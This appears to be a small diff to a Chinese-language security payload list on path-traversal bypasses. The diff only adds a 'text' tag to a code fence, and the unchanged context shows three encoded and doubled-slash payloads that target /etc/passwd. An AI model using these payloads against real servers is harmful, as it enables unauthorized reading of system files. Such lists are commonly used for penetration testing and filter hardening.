@@ -2,7 +2,7 @@
 
 ## 路径绕过
 
-```
+```text
 ....//....//....//etc/passwd
 ..%2f..%2f..%2fetc/passwd
 %2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd
